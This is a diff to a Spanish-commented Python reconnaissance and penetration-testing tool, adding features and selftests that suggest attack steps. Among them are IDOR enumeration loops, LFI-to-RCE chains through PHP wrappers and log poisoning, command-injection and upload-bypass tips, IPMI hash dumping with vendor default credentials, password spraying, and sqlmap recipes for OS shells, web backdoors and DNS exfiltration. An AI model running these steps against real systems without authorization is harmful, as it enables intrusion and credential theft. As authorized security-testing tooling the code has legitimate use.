+                # A#13 IDOR candidates: params con pinta de ref + valor seq/hash + JS crawleado.
+                _js_bodies = []
+                for _u in crawled["urls"][:40]:
+                    if _u.split("?")[0].endswith(".js"):
+                        _cs, _ch, _cb = _http_get(_u)
+                        if _cb:
+                            _js_bodies.append(_cb)
+                _idor = _idor_candidates(get_cands, _js_bodies)
+                if _idor:
+                    _brief = ", ".join(sorted({f"{h['param']}({h['value_type']})" for h in _idor[:6]}))
+                    res["findings"].append(("media",
+                        f"IDOR candidates {port}: {len(_idor)} param(s) con pinta de referencia — {_brief}"))
+                    _has_seq = any(h["value_type"] == "seq" for h in _idor)
+                    _has_opaque = any(h["value_type"] in ("md5", "sha1", "b64", "hex", "uuid") for h in _idor)
+                    if _has_seq:
+                        res["next"].append(
+                            "# IDOR mass-enum (seq): for i in $(seq 1 1000); do "
+                            f"curl -s -o out/$i.html '{_idor[0]['url']}' ; done   # autorizado → diff para encontrar privs")
+                    if _has_opaque:
+                        _bld_hit = next((h for h in _idor if h.get("builders")), None)
+                        _bld = ", ".join(_bld_hit["builders"]) if _bld_hit else ""
+                        res["next"].append(
+                            f"# IDOR opaco: busca el builder en JS {'(' + _bld + ' detectado)' if _bld else ''} → "
+                            "reversa el esquema (e.g. md5(btoa(uid))) y genera la lista de refs antes del bucle")
+                # A#17 cmdi candidates: params con nombre sink + context de la raíz. _root_body
+                # lo trae el bloque de verb-tampering (unas líneas arriba, dentro del mismo `if`).
+                _cmdi = _cmdi_candidates(get_cands, crawled["form_details"], _root_body or "")
+                if _cmdi:
+                    _br = ", ".join(sorted({h["name"] for h in _cmdi[:6]}))
+                    res["findings"].append(("media",
+                        f"CmdI candidates {port}: {len(_cmdi)} param(s) sospechoso(s) — {_br}"))
+                    res["next"] += _cmdi_tips(_cmdi)
                 # --crawl ya intentó ir headless solo (ver arriba). Si NO se pudo (no había navegador, o el
                 # headless falló y caímos al estático), el crawl no ejecutó JS ni capturó XHR/fetch: en apps
                 # JS-heavy/SPA (hay formularios o NO salió ningún parámetro GET) eso deja superficie sin ver.
@@ -6046,6 +7493,23 @@ def fp_web_slow(ip, p, res, whatweb_out, host, deep, hostname=None):
                             f"curl -s '{hit_url}'   # LFI confirmado arriba — prueba wrappers PHP "
                             f"(php://filter/convert.base64-encode/resource=...) para leer fuentes, "
                             f"o log poisoning (access.log/mail/SSH) para RCE")
+                        # A#2 LFI→RCE decision chain: UNA extra, lee php.ini → clasifica la rama.
+                        _flags = _lfi_php_rce_probe(url, script, param, host=hostname)
+                        if _flags:
+                            _ini = _flags.get("_php_ini_path", "?")
+                            _flag_summary = (
+                                f"allow_url_include={'On' if _flags['allow_url_include'] else 'Off'}, "
+                                f"expect_loaded={_flags['expect_loaded']}, "
+                                f"disable_functions={('sí' if _flags['disable_functions'] else 'no')}")
+                            res["findings"].append(("critica",
+                                f"LFI → php.ini leído desde '{_ini}' ({_flag_summary}) — rama de RCE en los pasos"))
+                            res["next"] += _lfi_rce_plan(_flags)
+                        else:
+                            res["next"].append(
+                                "# LFI → no se pudo leer php.ini vía php://filter sobre rutas comunes "
+                                "(ruta no estándar o filtro); prueba a mano: "
+                                f"curl '{hit_url.rsplit('=', 1)[0]}=php://filter/convert.base64-encode/resource=/etc/php/<ver>/apache2/php.ini'"
+                                " y decodifica con 'base64 -d'")
         else:
             res["missing"].append("katana")
 
@@ -6688,6 +8152,13 @@ def fp_finger(ip, ports, services, host, deep):
         res["findings"].append(("alta",
             f"Finger: {len(us)} usuario(s) enumerado(s) SIN autenticar — {', '.join(us[:20])}"
             + (" …" if len(us) > 20 else "")))
+        # A#6 unified identity pool: finger → ad_users.txt
+        try:
+            _base = Path(_commands_log() or ".").parent if _commands_log() else None
+            if _base:
+                _merge_extra_identities(str(_base), us, label=f"finger@{ip}")
+        except (OSError, AttributeError):
+            pass
     res["next"] += [
         f"finger-user-enum.pl -U /usr/share/seclists/Usernames/Names/names.txt -t {ip}   # enum masivo de usuarios (manual)",
         f"for u in root admin test svc backup; do finger $u@{ip}; done   # ampliar a mano otras cuentas probables",
@@ -6886,9 +8357,22 @@ def footprint_services(ip, services, host, extra_domain, deep, webs_fp, base=Non
                     f"sudo nmap -sU --script ipmi-version -p623 {ip}",
                     "msf > use auxiliary/scanner/ipmi/ipmi_dumphashes   # volcar hashes (RAKP)",
                 ])
+                _ipmi_text = ""
                 for _lbl, txt in _nse_for(services, host, ("ipmi",)):
+                    _ipmi_text += "\n" + (txt or "")
                     if "cipher" in txt.lower() and "zero" in txt.lower():
                         r["findings"].append(("alta", "IPMI: cipher 0 (login sin contraseña)"))
+                # A#26 IPMI vendor-aware default creds — intenta identificar el fabricante del
+                # BMC desde el ipmi-version NSE + banners de servicios Windows (webs admin).
+                _vendor_src = _ipmi_text + "\n" + "\n".join(
+                    (services or {}).get("banner", "") for _p in ports or [] if isinstance((services or {}).get("banner", ""), str))
+                for _p in ports or []:
+                    _vendor_src += "\n" + ((services.get(_p["port"], {}) or {}).get("product", "") if isinstance(services, dict) else "")
+                _vendor = _ipmi_vendor_from_text(_vendor_src)
+                if _vendor:
+                    r["findings"].append(("alta",
+                        f"IPMI vendor identificado: {_vendor.upper()} ({_IPMI_VENDOR_MAP[_vendor]['note']})"))
+                    r["next"] += _ipmi_vendor_tips(ip, _vendor)
                 out.append(r)
             elif proto == "postgres":
                 out.append(fp_generic("postgres", "PostgreSQL", ip, ports, services, host, (), [
@@ -8361,6 +9845,7 @@ def confirm_creds_spray(args, targets=None):
     else:
         combo_desc = f"{len(users)} usuario(s) × {len(passwords)} contraseña(s) = {n} combinaciones"
     pol_note = ""
+    spray_plan = None
     if targets and len(targets) == 1 and nxc_bin():
         ip = targets[0][0]
         info(f"--user-list/--pass-list grande: compruebo antes si hay política de bloqueo de "
@@ -8369,6 +9854,31 @@ def confirm_creds_spray(args, targets=None):
         if checked and locked:
             pol_note = (f" ⚠ POLÍTICA DE BLOQUEO ACTIVA ({detail}) — con {n} intentos por "
                         "servicio el riesgo de bloquear cuentas es REAL, no teórico.")
+            # A#1 Safe-Spray Planner (badpwdcount-aware): pide la lista completa --users y
+            # calcula el presupuesto por cuenta en ESTA ventana. Best-effort — no bloquea el
+            # resto del flow si algo falla.
+            nxc = nxc_bin()
+            if nxc:
+                _rc, _pol_out = run_capture([nxc, "smb", ip, "-u", "", "-p", "",
+                                             "--pass-pol"], timeout=15)
+                policy = _parse_pass_pol(_pol_out) if _pol_out else {}
+                _rcu, _us_out = run_capture([nxc, "smb", ip, "-u", "", "-p", "",
+                                             "--users"], timeout=20)
+                badpwd = _parse_badpwd_from_users(_us_out or "")
+                spray_plan = _safe_spray_plan(policy, badpwd, users)
+                _plan_line = _format_spray_plan(spray_plan, pass_count=len(passwords))
+                if _plan_line:
+                    info(_plan_line)
+                # Si el presupuesto SEGURO total es menor que el combo pedido → warning fuerte
+                if not spray_plan.get("unlimited"):
+                    _safe = spray_plan["total_safe"]
+                    _needed = len(passwords)
+                    _at_risk = [u for u, v in spray_plan["per_user"].items()
+                                if v < _needed]
+                    if _at_risk:
+                        pol_note += (f" ⚠ {len(_at_risk)} cuenta(s) a LOCKOUT en {_needed}"
+                                     f" intentos: {', '.join(_at_risk[:8])}"
+                                     + (" …" if len(_at_risk) > 8 else "") + ".")
         elif checked:
             pol_note = (f" Sin bloqueo detectado por SMB ({detail}) — ojo, eso no cubre otros "
                         "servicios (RDP, etc.) que puedan tener su propia política.")
@@ -18077,6 +19587,27 @@ def selftest():
     assert any("--file-read" in r and "--file-write" in r and "--os-shell" in r and "--os-cmd" in r for r in _sq)
     # NADA se ejecuta: todo son strings de recomendación que empiezan por 'sqlmap '
     assert all(r.startswith("sqlmap ") for r in _sq)
+    # --- gaps de la investigación (writeups/CVEs/wiki sqlmap), todo RECOMENDADO, nunca ejecutado ---
+    # línea 4: auth HTTP (--auth-type) y proxy Burp (--proxy) además de -r/cookie/JSON
+    assert any("--auth-type=" in r and "--auth-cred=" in r and "--proxy=" in r for r in _sq)
+    # N3: puntos que sqlmap no prueba por defecto → cabeceras (IP a mano, UA/Referer/Host por --level) y ruta REST (*)
+    assert any('X-Forwarded-For: 1*' in r and "/api/user/1*" in r and "Host@5" in r for r in _sq)
+    # N5: second-order (--second-req/--second-url) y exfil OOB por DNS (--dns-domain)
+    assert any("--second-req" in r and "--dns-domain=" in r for r in _sq)
+    # N1: oráculo manual cuando sqlmap no detecta (string/not-string/code), time-based aislado, hex/no-cast
+    assert any("--string=" in r and "--technique=T" in r and "--time-sec=" in r and "--hex" in r for r in _sq)
+    # N2: valor COMPUTADO anti-automatización → --eval (con el gotcha SQLMAP_UNSAFE_EVAL=1)
+    assert any("--eval=" in r and "SQLMAP_UNSAFE_EVAL=1" in r for r in _sq)
+    # N4: WAF por tipo (tamper map) + chunked/hpp/skip-urlencode + evasión rate/IP
+    assert any("--tamper=modsecurityversioned" in r and "--chunked" in r and "--hpp" in r
+               and "--skip-urlencode" in r for r in _sq)
+    # rama 2 enriquecida: UNION con --union-cols / --union-char
+    assert any("--union-cols=" in r and "--union-char=" in r for r in _sq)
+    # enum enriquecida: --sql-shell, --dump-format y el aviso de imposibles en SQLite
+    assert any("--sql-shell" in r and "--dump-format=" in r and "SQLite" in r for r in _sq)
+    # OS enriquecida (caso real Q2): fallback UDF→web-backdoor como www-data, DBA lee fuera del webroot, Oracle/SQLite no
+    assert any("web-backdoor" in r and "www-data" in r and "wp-config.php" in r
+               and "Oracle/SQLite" in r for r in _sq)
     # sin candidatos → sin recomendaciones
     assert _sqli_recos([], [], []) == []
     # formularios SIN campos (katana no los dio) → recomienda que sqlmap recorra el sitio (--crawl --forms)
@@ -18088,6 +19619,30 @@ def selftest():
                              "parameters": ["file", "__RequestVerificationToken"]}], ["http://x.com/up"])
     _pm = [r for r in _sqm if "--data" in r][0]
     assert "multipart" in _pm and '--csrf-token="__RequestVerificationToken"' in _pm and "--csrf-url=" in _pm
+    # Case #8 (anti-CSRF DISFRAZADO): sqlmap solo autodetecta el token si el nombre lleva csrf/xsrf/token;
+    # un nombre leetspeak como 't0ken' lo evade → falso negativo. palantir lo reconoce igual y marca --csrf-token.
+    _sqt = _sqli_recos([], [{"method": "POST", "action": "http://x.com/case8.php",
+                             "parameters": ["id", "t0ken"]}], ["http://x.com/case8.php"])
+    _pt = [r for r in _sqt if "--data" in r][0]
+    assert '--csrf-token="t0ken"' in _pt and "single-thread" in _pt   # token disfrazado detectado + gotcha --threads
+    # campo extra NO reconocible como token (ni leetspeak) → avisa de token anti-CSRF disfrazado a resolver a mano
+    _sqd = _sqli_recos([], [{"method": "POST", "action": "http://x.com/f", "parameters": ["id", "zz"]}],
+                       ["http://x.com/f"])
+    _pd = [r for r in _sqd if "--data" in r][0]
+    assert "DISFRAZADO" in _pd and "--csrf-token=<campo>" in _pd and '--csrf-token="' not in _pd
+    # Case #9 (valor único anti-automatización): mismo síntoma que #8 pero el valor extra NO es un token, solo
+    # debe cambiar en cada petición → --randomize (compatible con --threads, a diferencia de --csrf-token).
+    # GET con id + uid (caso real case9.php?id=1&uid=...):
+    _sq9 = _sqli_recos(["http://x.com/case9.php?id=1&uid=732902495"], [], [])
+    _g9 = [r for r in _sq9 if r.startswith('sqlmap -u "http://x.com/case9.php')][0]
+    assert "--randomize=uid" in _g9 and "--threads" in _g9      # valor único detectado en la query GET
+    # POST con un campo de valor único → tip --randomize y SIN --csrf-token (no es un token)
+    _sqp9 = _sqli_recos([], [{"method": "POST", "action": "http://x.com/c9", "parameters": ["id", "uid"]}],
+                        ["http://x.com/c9"])
+    _p9 = [r for r in _sqp9 if "--data" in r][0]
+    assert "--randomize=uid" in _p9 and '--csrf-token="' not in _p9
+    # el token disfrazado (#8) sigue yendo por --csrf-token, NO por --randomize (familias distintas)
+    assert "--randomize=" not in _pt
     # XHR/fetch del crawl headless (response.xhr_requests): endpoints dinámicos → params + form POST por el body
     _kxhr = _parse_katana_jsonl("\n".join([
         json.dumps({"request": {"endpoint": "http://x.com/app"},
@@ -18101,6 +19656,248 @@ def selftest():
     # --crawl headless: _chrome_bin detecta un navegador real del sistema (o None) → decide si el crawl
     # va HEADLESS (ejecuta JS/captura XHR) o cae al estático y OFRECE instalar chromium. Invariante sin red.
     assert _chrome_bin() is None or _chrome_bin() in _CHROME_BINS
+
+    # ═══════════════════════════ 2.9.0 — selftests del bucket A ═══════════════════════════
+
+    # A#4 Version→CVE banner matcher: ProFTPD 1.3.5 en rango → CVE-2015-3306 'critica'; fuera de rango → 0 hits.
+    _v = _banner_cves("220 ProFTPD 1.3.5 Server (Debian) [::ffff:192.0.2.1]")
+    assert _v and _v[0]["cve"] == "CVE-2015-3306" and _v[0]["severity"] == "critica"
+    assert _banner_cves("220 ProFTPD 1.3.6 Server") == []     # 1.3.6 > 1.3.5 → fuera de rango
+    _vs = _banner_cves("SSH-2.0-OpenSSH_7.4p1 Debian-10+deb9u7")
+    assert _vs and _vs[0]["cve"] == "CVE-2018-15473"          # OpenSSH <7.8 → userenum
+    assert _banner_cves("SSH-2.0-OpenSSH_9.0p1 Debian") == [] # 9.0 ≥ 7.8 → nada
+    _vsmtp = _banner_cves("220 mx.vuln.htb OpenSMTPD 6.6.1 ready")
+    assert _vsmtp and _vsmtp[0]["cve"] == "CVE-2020-7247"
+    _vprtg = _banner_cves("PRTG Network Monitor (Version 18.1.37.13946)")
+    assert _vprtg and _vprtg[0]["cve"] == "CVE-2018-9276"
+    assert _banner_cves("Server: nginx/1.25.3") == []         # sin match → lista vacía (nunca lanza)
+    # _ver_lt: comparación componente-a-componente con longitudes distintas
+    assert _ver_lt("1.3.5", "1.3.6") and not _ver_lt("1.3.6", "1.3.5")
+    assert _ver_lt("7.4p1", "7.8") and not _ver_lt("7.8", "7.4p1")
+    assert _ver_lt("2", "2.0.1") and not _ver_lt("2.0.1", "2")
+
+    # A#5a Policy-aware wordlist filter: política con min_len=12 complex=1 → filtro completo
+    _p = {"min_len": "12", "complex": "1"}
+    _fp_pipe = _policy_filter_pipeline(_p)
+    assert "grep -E '^.{12,}$'" in _fp_pipe and "[A-Z]" in _fp_pipe and "[0-9]" in _fp_pipe and "^A-Za-z0-9" in _fp_pipe
+    # complex=0 → solo longitud (nada de mayús/dig/especial)
+    _fp_simple = _policy_filter_pipeline({"min_len": "6", "complex": "0"})
+    assert "grep -E '^.{6,}$'" in _fp_simple and "[A-Z]" not in _fp_simple
+    # sin policy → genérico 8+mayus+dig+especial
+    _fp_def = _policy_filter_pipeline(None)
+    assert "{8," in _fp_def and "[A-Z]" in _fp_def
+
+    # A#5b Precise hydra form builder: con form_details reales (campos + CSRF) → cadena correcta.
+    _fd = {"method": "POST", "action": "https://x.com/login",
+           "parameters": ["username", "password", "csrf_token"]}
+    _hyd = _hydra_form_string(_fd, failure_probe="Invalid credentials")
+    assert _hyd is not None and _hyd["port"] == 443 and _hyd["ssl"] is True
+    assert "username=^USER^" in _hyd["body"] and "password=^PASS^" in _hyd["body"]
+    assert "csrf_token=<CSRF-del-GET-previo>" in _hyd["body"]   # CSRF detectado
+    assert "Invalid credentials" in _hyd["form_string"]
+    # _best_login_form prefiere el form con user+pass sobre otros POST
+    _best = _best_login_form([
+        {"method": "POST", "action": "/contact", "parameters": ["name", "message"]},
+        _fd,
+    ], [])
+    assert _best is _fd
+    # _wordlist_recos: con policy + form_details → la linea hydra lleva los campos REALES
+    _wr_full = _wordlist_recos("http://x.com/", [], None, policy=_p, form_details=[_fd],
+                                failure_probe="Invalid credentials")
+    _hydra_line = next((r for r in _wr_full if r.startswith("hydra ")), "")
+    assert "username=^USER^" in _hydra_line and "password=^PASS^" in _hydra_line
+    assert "Invalid credentials" in _hydra_line and "csrf_token=" in _hydra_line
+
+    # A#10 SPF parse: ip4:/ip6:/include: + RFC1918 detection
+    _spf = _parse_spf_record("v=spf1 ip4:10.1.2.3 ip4:172.16.0.0/12 ip4:8.8.8.8 "
+                              "include:spf.protection.outlook.com include:_spf.google.com -all")
+    assert "10.1.2.3" in _spf["ip4"] and "172.16.0.0/12" in _spf["ip4"]
+    assert "spf.protection.outlook.com" in _spf["includes"]
+    assert set(_spf_internal_ips(_spf["ip4"])) == {"10.1.2.3", "172.16.0.0/12"}   # 8.8.8.8 fuera
+    _provs = dict(_txt_providers(_spf["includes"]))
+    assert _provs["spf.protection.outlook.com"] == "Microsoft 365 / Exchange Online"
+    assert _provs["_spf.google.com"] == "Google Workspace"
+    # Texto no-SPF → listas vacías
+    assert _parse_spf_record("google-site-verification=xyz")["ip4"] == []
+    assert _parse_spf_record("") == {"ip4": [], "ip6": [], "includes": []}
+
+    # A#11 Cloud storage detector: S3/Azure/GCS en HTML
+    _cs = _cloud_storage_hits('<img src="https://mycompany-assets.s3.amazonaws.com/logo.png">'
+                               '<link href="https://cdn.mycompany.blob.core.windows.net/x.css">')
+    assert any(h["provider"] == "s3" and h["bucket"] == "mycompany-assets" for h in _cs)
+    assert any(h["provider"] == "azure" and "cdn.mycompany" in h["bucket"] for h in _cs)
+    assert _cloud_storage_hits("") == []
+    assert _cloud_storage_hits("nada de cloud aquí") == []
+
+    # A#12 Subdomain takeover: CNAME a S3/GitHub → candidato; con body que casa → confirmado
+    _tk = _takeover_from_cname("my-old-bucket.s3.amazonaws.com")
+    assert _tk and _tk["provider"] == "AWS S3" and _tk["status"] == "candidato"
+    _tk_c = _takeover_from_cname("my-old-bucket.s3.amazonaws.com",
+                                  "<Error><Code>NoSuchBucket</Code></Error>")
+    assert _tk_c["status"] == "confirmado"
+    assert _takeover_from_cname("legitimate.example.com") is None    # no casa ningún provider
+
+    # A#13 IDOR candidates: param con nombre + valor secuencial; builder JS reconocido
+    _idor = _idor_candidates(
+        ["http://x.com/api/user?id=42", "http://x.com/doc?uid=732902495", "http://x.com/x?foo=bar"],
+        ["var sig = CryptoJS.MD5(btoa(uid));", "function reg(){}"])
+    assert any(h["param"] == "id" and h["value_type"] == "seq" for h in _idor)
+    assert any(h["param"] == "uid" and h["value_type"] == "seq" for h in _idor)
+    assert not any(h["param"] == "foo" for h in _idor)
+    assert any("MD5" in str(h.get("builders", [])) for h in _idor)
+    assert _classify_idor_value("deadbeefdeadbeefdeadbeefdeadbeef") == "md5"
+    assert _classify_idor_value("4f6e1c7d-4c2a-4e0d-9a3b-1234567890ab") == "uuid"
+    assert _classify_idor_value("abc") is None
+
+    # A#14 Upload-form bypass: multipart + file → es upload; emite bypass tips
+    assert _is_upload_form({"method": "POST", "action": "/up", "enctype": "multipart/form-data",
+                            "parameters": ["file", "comment"]})
+    assert not _is_upload_form({"method": "POST", "action": "/x",
+                                "enctype": "application/x-www-form-urlencoded",
+                                "parameters": ["file"]})   # falla porque no es multipart
+    _ut = _upload_bypass_tips("/up")
+    assert any("doble-extensión" in t for t in _ut) and any("GIF89a" in t or "GIF8" in t for t in _ut)
+
+    # A#15 HTTP verb-tampering: 403 con Allow → tips; 200 sin verbs raros → sin tips
+    _vt = _verb_tamper_tips("http://x.com/admin", 403, "GET, POST, OPTIONS, HEAD")
+    assert any("verb tampering" in t for t in _vt)
+    assert any("HEAD" in t and "bypass" in t for t in _vt)
+    _vt_safe = _verb_tamper_tips("http://x.com/", 200, "GET, HEAD")
+    assert _vt_safe == []
+    _vt_put = _verb_tamper_tips("http://x.com/", 200, "GET, PUT, DELETE")
+    assert any("PUT habilitado" in t for t in _vt_put)
+
+    # A#17 Cmdi candidates: 'ip' en URL + contexto 'ping tool' → strong_context
+    _ci = _cmdi_candidates(["http://x.com/ping?ip=1.1.1.1"], [],
+                            page_source="<h1>Ping Tool - Network diagnostic</h1>")
+    assert _ci and _ci[0]["name"] == "ip" and _ci[0]["strong_context"] is True
+    _ci2 = _cmdi_candidates([], [{"method": "POST", "action": "/nslookup",
+                                    "parameters": ["host", "type"]}])
+    assert any(h["name"] == "host" for h in _ci2)
+    _ctips = _cmdi_tips(_ci)
+    assert any("operadores" in t for t in _ctips) and any("${IFS}" in t for t in _ctips)
+
+    # A#20 MX classifier: Microsoft 365 → 'cloud'; MX self-hosted → 'self-hosted'; mixto
+    _c365 = _classify_mx(["mycompany-com.mail.protection.outlook.com"])
+    assert _c365["kind"] == "cloud"
+    _cself = _classify_mx(["mail.inlanefreight.htb"])
+    assert _cself["kind"] == "self-hosted"
+    _mix = _classify_mx(["mail.inlanefreight.htb", "aspmx.l.google.com"])
+    assert _mix["kind"] == "mixto"
+    _tips365 = _mail_stack_tips(_c365)
+    assert any("o365spray" in t for t in _tips365)
+    _tipsself = _mail_stack_tips(_cself)
+    assert any("smtp-user-enum" in t for t in _tipsself)
+
+    # A#24 nfs-ls: parsea entradas + marca ficheros sensibles + UID=0
+    _nfs_out = ("-rw-------  1000 1000 1679  2024-01-01 12:00 id_rsa\n"
+                "-rw-r--r--  0    0    1024  2024-01-01 12:00 /etc/shadow\n"
+                "-rw-r--r--  1001 1001 42    2024-01-01 12:00 readme.txt\n")
+    _nfs = _parse_nfs_ls(_nfs_out)
+    assert len(_nfs) == 3 and _nfs[0]["uid"] == 1000 and _nfs[0]["name"] == "id_rsa"
+    _sens = _nfs_sensitive_files_from_ls(_nfs_out)
+    _names = {s["name"] for s in _sens}
+    assert "id_rsa" in _names   # fichero sensible
+    assert any("UID=0 (root)" in s["reasons"] for s in _sens if s["name"].endswith("shadow"))
+
+    # A#25 mail ssl-cert: parse CN/emailAddress + capabilities
+    _crt = _parse_mail_ssl_cert(
+        "Subject: C=US, O=Mycorp, CN=mail1.inlanefreight.htb, emailAddress=cry0l1t3@inlanefreight.htb\n"
+        "Subject Alternative Name: DNS:mail1.inlanefreight.htb DNS:imap.inlanefreight.htb")
+    assert "mail1.inlanefreight.htb" in _crt["hostnames"]
+    assert "imap.inlanefreight.htb" in _crt["hostnames"]
+    assert "cry0l1t3@inlanefreight.htb" in _crt["emails"]
+    _caps = _parse_mail_capabilities("Capabilities: STLS LOGINDISABLED AUTH=PLAIN")
+    assert _caps["starttls"] and _caps["login_disabled"] and _caps["auth_plain"]
+
+    # A#26 IPMI vendor-aware default creds
+    assert _ipmi_vendor_from_text("ipmi-version 2.0, manufacturer: Dell Inc. (iDRAC)") == "dell"
+    assert _ipmi_vendor_from_text("Hewlett-Packard iLO 4") == "hp"
+    assert _ipmi_vendor_from_text("Supermicro BMC") == "supermicro"
+    assert _ipmi_vendor_from_text("nada reconocible") is None
+    _itips = _ipmi_vendor_tips("10.0.0.1", "dell")
+    assert any("root" in t and "calvin" in t for t in _itips)
+
+    # A#1 Safe-Spray Planner (badpwdcount-aware)
+    _bp_out = ("SMB  10.0.0.1  445  DC  alice       0  2024-01-01 12:00\n"
+                "SMB  10.0.0.1  445  DC  bob         3  2024-01-01 12:00\n"
+                "SMB  10.0.0.1  445  DC  carol       4  2024-01-01 12:00\n")
+    _bp = _parse_badpwd_from_users(_bp_out)
+    assert _bp == {"alice": 0, "bob": 3, "carol": 4}
+    _pol = {"lockout_threshold": "5", "lockout_reset": "30 minutes"}
+    _plan = _safe_spray_plan(_pol, _bp, ["alice", "bob", "carol", "dave"])
+    assert _plan["threshold"] == 5 and _plan["per_user"]["alice"] == 4   # 5-1-0=4 presupuesto
+    assert _plan["per_user"]["bob"] == 1 and _plan["per_user"]["carol"] == 0   # carol a 1 del límite
+    assert _plan["per_user"]["dave"] == 4    # sin registro → bp=0 → 5-1-0=4
+    assert _plan["unlimited"] is False and _plan["total_safe"] == 9
+    # Sin política de bloqueo → ilimitado
+    _plan_u = _safe_spray_plan({"lockout_threshold": "None"}, {}, ["x"])
+    assert _plan_u["unlimited"] is True
+    _f = _format_spray_plan(_plan, pass_count=3)
+    assert "threshold=5" in _f and "presupuesto SEGURO" in _f
+
+    # A#2 LFI→RCE decision chain: parse php.ini + ramifica por allow_url_include / expect
+    _ini_au = ("[PHP]\nallow_url_include = On\nallow_url_fopen = On\n")
+    _f_au = _parse_php_ini_flags(_ini_au)
+    assert _f_au["allow_url_include"] is True
+    _plan_au = _lfi_rce_plan(_f_au)
+    assert any("allow_url_include=On" in t for t in _plan_au)
+    assert any("data://" in t for t in _plan_au)
+    # expect loaded → shell directo
+    _ini_ex = ("[PHP]\nallow_url_include = Off\nextension=expect.so\n")
+    _f_ex = _parse_php_ini_flags(_ini_ex)
+    assert _f_ex["expect_loaded"] is True
+    assert any("expect://" in t for t in _lfi_rce_plan(_f_ex))
+    # sin nada → log poisoning fallback
+    _ini_off = ("[PHP]\nallow_url_include = Off\nallow_url_fopen = On\n")
+    _f_off = _parse_php_ini_flags(_ini_off)
+    _plan_off = _lfi_rce_plan(_f_off)
+    assert any("log poisoning" in t for t in _plan_off)
+    assert any("access.log" in t for t in _plan_off) and any("PHPSESSID" in t for t in _plan_off)
+    # disable_functions con system → warning
+    _ini_df = ("[PHP]\nallow_url_include = On\ndisable_functions = system,exec,passthru\n")
+    _plan_df = _lfi_rce_plan(_parse_php_ini_flags(_ini_df))
+    assert any("disable_functions" in t for t in _plan_df)
+    # URI builder correcto
+    assert _php_filter_uri_for("/etc/php/8.3/apache2/php.ini") == \
+        "php://filter/convert.base64-encode/resource=/etc/php/8.3/apache2/php.ini"
+
+    # A#3 SNMP loot parser: sysContact email + LanMgr users + software
+    _snmp_out = (
+        "SNMPv2-MIB::sysContact.0 = STRING: mrb3n@inlanefreight.htb\n"
+        "1.3.6.1.4.1.77.1.2.25.1.1.4 = STRING: \"Administrator\"\n"
+        "1.3.6.1.4.1.77.1.2.25.1.1.5 = STRING: \"svc_sql\"\n"
+        "1.3.6.1.2.1.25.6.3.1.2.1 = STRING: \"proftpd-basic_1.3.5c-2\"\n"
+        "1.3.6.1.2.1.25.6.3.1.2.2 = STRING: \"openssh-server 7.4p1\"\n")
+    _loot = _parse_snmp_loot(_snmp_out)
+    assert "mrb3n@inlanefreight.htb" in _loot["emails"]
+    assert "Administrator" in _loot["users"] and "svc_sql" in _loot["users"]
+    assert any("proftpd-basic" in sw for sw in _loot["software"])
+    assert _loot["raw_lines"] == 5
+
+    # A#6 Unified identity pool: normalización (email local, DOM\user, dedup case-insensitive)
+    _norm = _normalize_identities([
+        "cry0l1t3@inlanefreight.htb",
+        "INLANEFREIGHT\\Administrator",
+        "administrator",   # dedup case-insensitive con la anterior
+        "",                # vacío → fuera
+        "S-1-5-21-123",    # SID → fuera
+        "svc$",            # cuenta de equipo → dentro
+        "bo bo",           # espacio → fuera
+    ])
+    assert _norm == ["cry0l1t3", "Administrator", "svc$"]
+
+    # Sanity: todas las helpers nuevas se importan sin fallar
+    for _fn in (_ver_tuple, _ver_lt, _banner_cves, _parse_spf_record, _spf_internal_ips,
+                _txt_providers, _cloud_storage_hits, _takeover_from_cname, _idor_candidates,
+                _is_upload_form, _upload_bypass_tips, _verb_tamper_tips, _cmdi_candidates,
+                _cmdi_tips, _classify_mx, _mail_stack_tips, _parse_nfs_ls,
+                _nfs_sensitive_files_from_ls, _parse_mail_ssl_cert, _parse_mail_capabilities,
+                _ipmi_vendor_from_text, _ipmi_vendor_tips, _parse_badpwd_from_users,
+                _safe_spray_plan, _format_spray_plan, _parse_php_ini_flags, _lfi_rce_plan,
+                _php_filter_uri_for, _parse_snmp_loot, _normalize_identities,
+                _policy_filter_pipeline, _best_login_form, _hydra_form_string):
+        assert callable(_fn)
     # --nuclei: parseo del jsonl (tolerante a líneas no-JSON) + orden/mapeo de severidad
     _nuclei_jsonl = "\n".join([
         json.dumps({"template-id": "tls-version", "info": {"name": "TLS", "severity": "low"}, "matched-at": "x:443"}),
